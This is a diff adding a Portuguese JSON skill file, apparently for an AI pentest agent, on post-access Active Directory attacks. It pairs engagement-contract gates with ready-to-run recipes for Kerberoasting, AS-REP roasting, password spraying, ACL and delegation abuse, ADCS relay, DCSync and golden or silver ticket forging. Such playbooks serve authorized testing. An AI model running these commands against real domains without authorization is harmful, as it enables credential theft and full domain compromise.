@@ -1,0 +1,311 @@
+{
+  "skill": "active-directory",
+  "group": "operations",
+  "routed_by": "signal",
+  "signals": [
+    "porta-kerberos-ldap-aberta",
+    "credencial-de-dominio"
+  ],
+  "tier": "forte",
+  "phase": "pos-acesso",
+  "gates": [
+    {
+      "contract_field": "Técnicas permitidas",
+      "applies_when": "sempre; qualquer técnica de domínio",
+      "on_missing": "Pare e volte a `engagement-recon`; campo vazio não autoriza a técnica"
+    },
+    {
+      "contract_field": "Limite de taxa",
+      "applies_when": "sempre; coleta e consultas ao DC",
+      "on_missing": "Fique na coleta restrita ao DC"
+    },
+    {
+      "contract_field": "Técnicas permitidas",
+      "applies_when": "Para coleta em escala (tocar cada host ou enviar lista ao KDC)",
+      "on_missing": "Fique na coleta restrita ao DC"
+    },
+    {
+      "contract_field": "Tentativas de autenticação",
+      "applies_when": "Para spraying, validação de credencial e qualquer autenticação",
+      "on_missing": "Não execute spraying; leia a política e fique abaixo do lockout"
+    },
+    {
+      "contract_field": "Dados e credenciais",
+      "applies_when": "Para roasting e quebra offline de hashes",
+      "on_missing": "Liste as contas expostas e não peça os tickets"
+    },
+    {
+      "contract_field": "Persistência e modificações",
+      "applies_when": "Para alterar objeto (ACL, SPN, grupo, template, GPO), coerção, relay ou persistência",
+      "on_missing": "Não altere; registre o caminho como identificado e não explorado"
+    },
+    {
+      "contract_field": "Dados e credenciais",
+      "applies_when": "Para DCSync (contas replicáveis nomeadas)",
+      "on_missing": "Não replique; a posse do direito, lida no objeto, é a evidência"
+    }
+  ],
+  "recipes": [
+    {
+      "name": "ACL: backup antes de escrever",
+      "when": "Passo 9; alteração com inverso",
+      "cmd": "dacledit.py -action backup -file dacl-<objeto>.bak -target '<objeto>' corp.local/<user>:'<senha>' -dc-ip <dc>\n# volta ao estado copiado:\ndacledit.py -action restore -file dacl-<objeto>.bak corp.local/<user>:'<senha>' -dc-ip <dc>",
+      "rate_param": "",
+      "produces": "DACL do objeto salva"
+    },
+    {
+      "name": "ACL: escrita por bloodyAD",
+      "when": "Passo 9; item nominal",
+      "cmd": "# não verificado nesta revisão (bloodyAD não estava instalado); confira `bloodyAD set object -h`\nbloodyAD -d corp.local -u <user> -p '<senha>' --host <dc> set object <vitima> servicePrincipalName -v 'prova/<id-do-engajamento>'\nGetUserSPNs.py corp.local/<user>:'<senha>' -dc-ip <dc> -request-user <vitima> -outputfile kerb-<vitima>.txt\n# inverso: restaurar o valor anterior do atributo (vazio, se não havia SPN)\nbloodyAD -d corp.local -u <user> -p '<senha>' --host <dc> set object <vitima> servicePrincipalName",
+      "rate_param": "",
+      "produces": "Direito escrito no objeto (confira a versão)"
+    },
+    {
+      "name": "ACL: entrar em grupo (AddMember)",
+      "when": "Passo 9; item nominal",
+      "cmd": "net rpc group addmem '<grupo>' '<user>' -U 'corp.local/<user>%<senha>' -S <dc>\nnet rpc group members '<grupo>' -U 'corp.local/<user>%<senha>' -S <dc>         # conferência\n# inverso:\nnet rpc group delmem '<grupo>' '<user>' -U 'corp.local/<user>%<senha>' -S <dc>",
+      "rate_param": "",
+      "produces": "Membro acrescentado ao grupo"
+    },
+    {
+      "name": "ACL: escrever ACE (WriteDacl)",
+      "when": "Passo 9; item nominal",
+      "cmd": "dacledit.py -action write -rights WriteMembers -principal <user> -target '<grupo>' corp.local/<user>:'<senha>' -dc-ip <dc>\n# inverso:\ndacledit.py -action remove -rights WriteMembers -principal <user> -target '<grupo>' corp.local/<user>:'<senha>' -dc-ip <dc>",
+      "rate_param": "",
+      "produces": "ACE WriteMembers escrita"
+    },
+    {
+      "name": "ACL: ler/assumir dono (WriteOwner)",
+      "when": "Passo 9; item nominal",
+      "cmd": "owneredit.py -action read  -target '<objeto>' corp.local/<user>:'<senha>' -dc-ip <dc>     # anote o dono original\nowneredit.py -action write -new-owner <user> -target '<objeto>' corp.local/<user>:'<senha>' -dc-ip <dc>\n# inverso:\nowneredit.py -action write -new-owner '<dono_original>' -target '<objeto>' corp.local/<user>:'<senha>' -dc-ip <dc>",
+      "rate_param": "",
+      "produces": "Dono do objeto lido ou alterado"
+    },
+    {
+      "name": "ACL: trocar senha (ForceChangePassword)",
+      "when": "Passo 9; irreversível, conta de teste",
+      "cmd": "net rpc password '<conta_de_teste>' '<senha_nova>' -U 'corp.local/<user>%<senha>' -S <dc>",
+      "rate_param": "",
+      "produces": "Senha de conta de teste trocada"
+    },
+    {
+      "name": "RBCD: criar conta de máquina",
+      "when": "Passo 9; item nominal",
+      "cmd": "addcomputer.py -computer-name 'PT-<id>$' -computer-pass '<senha_longa>' corp.local/<user>:'<senha>' -dc-ip <dc>\nrbcd.py -delegate-from 'PT-<id>$' -delegate-to '<ALVO>$' -action read  corp.local/<user>:'<senha>' -dc-ip <dc>   # estado anterior\nrbcd.py -delegate-from 'PT-<id>$' -delegate-to '<ALVO>$' -action write corp.local/<user>:'<senha>' -dc-ip <dc>\ngetST.py -spn 'cifs/<alvo>.corp.local' -impersonate <conta_autorizada> -dc-ip <dc> 'corp.local/PT-<id>$:<senha_longa>'\n\n# inversos:\nrbcd.py -delegate-from 'PT-<id>$' -delegate-to '<ALVO>$' -action remove corp.local/<user>:'<senha>' -dc-ip <dc>\naddcomputer.py -delete -computer-name 'PT-<id>$' corp.local/<conta_com_direito>:'<senha>' -dc-ip <dc>",
+      "rate_param": "",
+      "produces": "Conta de máquina para RBCD"
+    },
+    {
+      "name": "Delegation: S4U (getST)",
+      "when": "Passo 9",
+      "cmd": "getST.py -spn '<spn_listado>' -impersonate <conta_autorizada> -dc-ip <dc> corp.local/<conta_svc>:'<senha>'",
+      "rate_param": "",
+      "produces": "Ticket de serviço personificando conta"
+    },
+    {
+      "name": "Coerção (PrinterBug/PetitPotam)",
+      "when": "Passo 9; item nominal e alvo nomeado",
+      "cmd": "printerbug.py 'corp.local/<user>:<senha>'@<alvo_nomeado> <host_com_delegation>     # não conferido nesta revisão",
+      "rate_param": "",
+      "produces": "Autenticação forçada do host alvo"
+    },
+    {
+      "name": "ADCS: achar templates vulneráveis",
+      "when": "Passo 10",
+      "cmd": "certipy find -u <user>@corp.local -p '<senha>' -dc-ip <dc> -vulnerable -stdout\ncertipy find -u <user>@corp.local -p '<senha>' -dc-ip <dc> -enabled -json -output adcs      # guardar no log",
+      "rate_param": "",
+      "produces": "Templates e CA marcados ESC"
+    },
+    {
+      "name": "ADCS: pedir certificado",
+      "when": "Passo 10",
+      "cmd": "certipy req -u <user>@corp.local -p '<senha>' -dc-ip <dc> -target <host_da_ca> -ca '<NOME-DA-CA>' \\\n  -template '<Template>' -upn '<conta_autorizada>@corp.local' -sid '<SID_da_conta_autorizada>'\ncertipy auth -pfx <conta_autorizada>.pfx -dc-ip <dc>",
+      "rate_param": "",
+      "produces": "Certificado emitido pelo template"
+    },
+    {
+      "name": "ADCS: abuso por classe ESC",
+      "when": "Passo 10; item nominal",
+      "cmd": "# não verificado nesta revisão: os nomes das opções mudaram entre a série 4 e a 5; confira `certipy template -h`\ncertipy template -u <user>@corp.local -p '<senha>' -dc-ip <dc> -template '<Template>' -save-configuration <Template>.json\n# ... alteração e prova ...\ncertipy template -u <user>@corp.local -p '<senha>' -dc-ip <dc> -template '<Template>' -write-configuration <Template>.json",
+      "rate_param": "",
+      "produces": "Conforme a classe (confira a série do certipy)"
+    },
+    {
+      "name": "ADCS: relay para a CA (ESC8)",
+      "when": "Passo 10; item nominal",
+      "cmd": "certipy relay -target 'http://<host_da_ca>' -template '<Template>'       # ESC8; escuta na máquina de ataque",
+      "rate_param": "",
+      "produces": "Certificado via relay NTLM"
+    },
+    {
+      "name": "AS-REP sem credencial (lista)",
+      "when": "Passo 6; gate de coleta em escala",
+      "cmd": "# Sem credencial, com a lista de nomes já confirmada (lista enviada ao KDC: gate de coleta em escala):\nGetNPUsers.py corp.local/ -usersfile contas-sem-preauth.txt -no-pass -dc-ip <dc> -format hashcat -outputfile asrep.txt\n# Com credencial, o LDAP indica as contas:\nGetNPUsers.py corp.local/<user>:'<senha>' -request -dc-ip <dc> -format hashcat -outputfile asrep.txt\n# equivalente: nxc ldap <dc> -u <user> -p '<senha>' --asreproast asrep.txt",
+      "rate_param": "manual: conta no saldo (Tentativas de autenticação)",
+      "produces": "Hashes AS-REP das contas sem preauth"
+    },
+    {
+      "name": "Kerberoast (GetUserSPNs)",
+      "when": "Passo 6; Dados e credenciais",
+      "cmd": "GetUserSPNs.py corp.local/<user>:'<senha>' -dc-ip <dc>                                  # só lista\nGetUserSPNs.py corp.local/<user>:'<senha>' -dc-ip <dc> -request-user <conta_svc> -outputfile kerb.txt\n# todas de uma vez (mais volume no DC): acrescente -request no lugar de -request-user\n# equivalente: nxc ldap <dc> -u <user> -p '<senha>' --kerberoasting kerb.txt\n# Windows: Rubeus.exe kerberoast /user:<conta_svc> /outfile:kerb.txt",
+      "rate_param": "",
+      "produces": "Hashes de contas com SPN"
+    },
+    {
+      "name": "Quebra offline (AS-REP/TGS)",
+      "when": "Passo 6",
+      "cmd": "hashcat -m 18200 asrep.txt <wordlist>                     # AS-REP\nhashcat -m 13100 kerb.txt  <wordlist> -r <regra>          # TGS RC4\nhashcat -m 19700 kerb.txt  <wordlist>                     # TGS AES256 (19600 para AES128)",
+      "rate_param": "",
+      "produces": "Senha quebrada ou wordlist esgotada"
+    },
+    {
+      "name": "Validar credencial quebrada (getTGT)",
+      "when": "Passo 8",
+      "cmd": "getTGT.py corp.local/<conta_svc>:'<senha_quebrada>' -dc-ip <dc>",
+      "rate_param": "manual: 1 tentativa (Tentativas de autenticação)",
+      "produces": "TGT emitido para a conta"
+    },
+    {
+      "name": "Spraying (kerbrute)",
+      "when": "Passo 7; gate completo",
+      "cmd": "kerbrute passwordspray -d corp.local --dc <dc> contas-permitidas.txt '<senha_do_teste>'\nnxc smb <dc> -u contas-permitidas.txt -p '<senha_do_teste>' --continue-on-success",
+      "rate_param": "manual: lista permitida, 1 rodada por vez (Tentativas de autenticação)",
+      "produces": "Contas que aceitam a senha testada"
+    },
+    {
+      "name": "DCSync de uma conta",
+      "when": "Passo 11; item nominal",
+      "cmd": "secretsdump.py -just-dc-user '<conta_autorizada>' corp.local/<user>:'<senha>'@<dc>\n# Windows: mimikatz  lsadump::dcsync /domain:corp.local /user:<conta_autorizada>",
+      "rate_param": "",
+      "produces": "Hash da conta autorizada"
+    },
+    {
+      "name": "DCSync completo (NTLM)",
+      "when": "Passo 11; item nominal (irreversível)",
+      "cmd": "secretsdump.py -just-dc-ntlm corp.local/<user>:'<senha>'@<dc> -outputfile ntds-<id>",
+      "rate_param": "",
+      "produces": "Hashes NTLM do domínio"
+    },
+    {
+      "name": "Silver/golden ticket",
+      "when": "Passos 11 e 13; item nominal",
+      "cmd": "# Silver: chave da conta de serviço ou de máquina; acesso só àquele serviço\nticketer.py -nthash <hash_do_servico> -domain-sid <SID> -domain corp.local -spn 'cifs/<host>.corp.local' <usuario_existente>\n# Golden: chave do krbtgt\nticketer.py -aesKey <krbtgt_aes256> -domain-sid <SID> -domain corp.local <usuario_existente>",
+      "rate_param": "",
+      "produces": "Ticket forjado para o serviço ou domínio"
+    },
+    {
+      "name": "Trust: ticket entre domínios",
+      "when": "Passo 12; item nominal",
+      "cmd": "ticketer.py -aesKey <krbtgt_do_filho_aes256> -domain-sid <SID_do_filho> -domain filho.corp.local \\\n  -extra-sid <SID_da_raiz>-519 <usuario_existente>",
+      "rate_param": "",
+      "produces": "Ticket pela chave de trust"
+    },
+    {
+      "name": "Enumeração anônima do DC",
+      "when": "Passo 2",
+      "cmd": "nxc smb <dc>                                              # nome, domínio, assinatura SMB, build\nldapsearch -x -H ldap://<dc> -s base namingcontexts       # contextos LDAP sem bind\nrpcclient -U '' -N <dc>                                   # querydominfo, enumdomusers se a sessão nula abrir\nenum4linux-ng -A <dc>                                     # usuários, grupos, shares, política por sessão nula\nnxc smb <dc> -u '' -p '' --pass-pol                       # política de senha, se a sessão nula permitir",
+      "rate_param": "",
+      "produces": "Nome, domínio, assinatura e build"
+    },
+    {
+      "name": "Enumeração de usuários (RID brute)",
+      "when": "Passo 2; coleta em escala",
+      "cmd": "nxc smb <dc> -u '' -p '' --rid-brute                      # percorre RIDs\nkerbrute userenum -d corp.local --dc <dc> nomes-da-organizacao.txt",
+      "rate_param": "",
+      "produces": "Lista de contas por RID"
+    },
+    {
+      "name": "Política de senha e lockout",
+      "when": "Passo 3",
+      "cmd": "nxc smb <dc> -u <user> -p '<senha>' --pass-pol            # threshold, janela de observação, duração do bloqueio\nnxc smb <dc> -u <user> -p '<senha>' --users --groups\nnxc smb <dc> -u <user> -p '<senha>' --shares              # só no DC; varrer shares de outros hosts é escala\n\n# Contas com SPN e contas sem pré-autenticação, só leitura (não pede ticket):\nldapsearch -x -H ldap://<dc> -D '<user>@corp.local' -w '<senha>' -b 'dc=corp,dc=local' \\\n  '(&(objectCategory=person)(objectClass=user)(servicePrincipalName=*))' sAMAccountName servicePrincipalName memberOf\nldapsearch -x -H ldap://<dc> -D '<user>@corp.local' -w '<senha>' -b 'dc=corp,dc=local' \\\n  '(&(objectClass=user)(userAccountControl:1.2.840.113556.1.4.803:=4194304))' sAMAccountName\n\n# Descrições costumam guardar senha em claro:\nldapsearch -x -H ldap://<dc> -D '<user>@corp.local' -w '<senha>' -b 'dc=corp,dc=local' \\\n  '(objectClass=user)' sAMAccountName description\n\n# Contador de falhas por conta, antes de qualquer spraying:\nldapsearch -x -H ldap://<dc> -D '<user>@corp.local' -w '<senha>' -b 'dc=corp,dc=local' \\\n  '(objectClass=user)' sAMAccountName badPwdCount lockoutTime",
+      "rate_param": "",
+      "produces": "Threshold e janela de observação"
+    },
+    {
+      "name": "Coleta restrita ao DC (LDAP)",
+      "when": "Passos 3-4",
+      "cmd": "# Padrão: só LDAP contra o DC (usuários, grupos, ACL, trusts, delegation)\nbloodhound-python -u <user> -p '<senha>' -d corp.local -ns <dc> -c DCOnly --zip\n\n# Coleta em escala: acrescenta sessões e grupos locais, conectando em cada computador do domínio\nbloodhound-python -u <user> -p '<senha>' -d corp.local -ns <dc> -c All --zip\nnxc ldap <dc> -u <user> -p '<senha>' --bloodhound --collection All --dns-server <dc>",
+      "rate_param": "",
+      "produces": "Usuários, grupos, ACL, trusts, delegation"
+    },
+    {
+      "name": "Conferir aresta no objeto (dacledit read)",
+      "when": "Passo 5",
+      "cmd": "dacledit.py -action read -target '<objeto>' -principal '<quem>' corp.local/<user>:'<senha>' -dc-ip <dc>\nldapsearch -x -H ldap://<dc> -D '<user>@corp.local' -w '<senha>' -b 'dc=corp,dc=local' \\\n  '(sAMAccountName=<objeto>)' userAccountControl msDS-AllowedToDelegateTo msDS-AllowedToActOnBehalfOfOtherIdentity",
+      "rate_param": "",
+      "produces": "ACE efetiva no objeto"
+    },
+    {
+      "name": "GPP em SYSVOL (cpassword)",
+      "when": "Passo 3",
+      "cmd": "nxc smb <dc> -u <user> -p '<senha>' -M gpp_password       # módulo não conferido nesta revisão\n# manual: localizar Groups.xml, Services.xml, ScheduledTasks.xml em \\\\<dc>\\SYSVOL e\ngpp-decrypt '<cpassword>'",
+      "rate_param": "",
+      "produces": "Senha de GPP decifrada"
+    },
+    {
+      "name": "LAPS: senha de um host nomeado",
+      "when": "Passo 3; host nomeado",
+      "cmd": "# não verificado nesta revisão: atributo `ms-Mcs-AdmPwd` no LAPS legado; no Windows LAPS, `msLAPS-Password` (ou a variante cifrada)\nldapsearch -x -H ldap://<dc> -D '<user>@corp.local' -w '<senha>' -b 'dc=corp,dc=local' \\\n  '(sAMAccountName=<HOST_NOMEADO>$)' ms-Mcs-AdmPwd msLAPS-Password",
+      "rate_param": "",
+      "produces": "Senha local administrada (confira o atributo)"
+    },
+    {
+      "name": "Consulta LDAP direta",
+      "when": "Passos 3-5",
+      "cmd": "ldapsearch -x -H ldap://<dc> -D '<user>@corp.local' -w '<senha>' -b 'CN=System,dc=corp,dc=local' \\\n  '(objectClass=trustedDomain)' name trustDirection trustType trustAttributes",
+      "rate_param": "",
+      "produces": "Objetos e atributos por ldapsearch"
+    }
+  ],
+  "finding": {
+    "emits": true,
+    "reviewer_requires": "O resultado que o domínio devolveu, não a ferramenta ter rodado: TGT ou resposta de autenticação para a credencial, `whoami /groups` no destino para escalada, hash da conta autorizada para DCSync, certificado que autenticou como a conta alvo. Comando, resposta e horário guardados. Aresta de grafo sem a pré-condição lida no objeto (ACE, flag, SPN, template, delegation) é `suspeita`; lida e sem exploração é `inconclusiva` com a lacuna 'impacto não demonstrado'. Falsos positivos: direito herdado bloqueado, grafo desatualizado, hash não quebrado tomado por credencial, skew/timeout tomado por negativa, senha válida em conta desabilitada, conta fora do escopo. O saldo cobre cada tentativa. Ação irreversível sem item nominal invalida o artefato. Reexecuta só leitura."
+  },
+  "exit": "O objetivo do contrato atingido, ou cada caminho do grafo entre o que você controla e o objetivo (os do caminho mais curto) com veredito, comando e resposta no `log.md`. Só mapeamento: lista de caminhos, cada aresta conferida por leitura do objeto e marcada 'identificado, não explorado', sem ticket pedido, senha testada ou objeto alterado. A tabela de alterações fechada (removido e conferido, ou pendência com motivo; túnel ou sessão usado pela skill seguinte segue aberto, nomeado) e o saldo de tentativas atualizado. Pare antes em lockout, instabilidade, fim da janela ou condição de parada.",
+  "next": [
+    {
+      "when": "Credencial comprovada a validar em hosts nomeados, coleta no host, pass-the-hash, pass-the-ticket, exec remoto",
+      "skill": "post-exploitation"
+    },
+    {
+      "when": "SYSTEM local necessário num host do caminho",
+      "skill": "privesc-windows"
+    },
+    {
+      "when": "Sub-rede do domínio sem rota",
+      "skill": "pivoting-tunneling"
+    },
+    {
+      "when": "Nenhuma aresta cede",
+      "skill": "progression"
+    },
+    {
+      "when": "Contrato não cobre a técnica ou o domínio vizinho",
+      "skill": "engagement-recon"
+    },
+    {
+      "when": "Credencial Enterprise de domínio ainda por obter na camada de rádio Wi-Fi",
+      "skill": "wireless-pentest"
+    },
+    {
+      "when": "Vereditos e reversões fechados",
+      "skill": "report-retest"
+    }
+  ],
+  "manual": {
+    "path": "SKILL.md",
+    "sections": [
+      "Quando usar e quando não usar",
+      "Entrada exigida",
+      "Fluxo de decisão",
+      "Regras e limites",
+      "O que o revisor exige",
+      "Escolha do vetor",
+      "Critério de saída",
+      "Próxima skill",
+      "Recursos",
+      "Referências"
+    ]
+  },
+  "sha256_skill": "cecaa8690a602123252bc93eb20985339a0aadcbb44d6a8c05747a878036139f"
+}
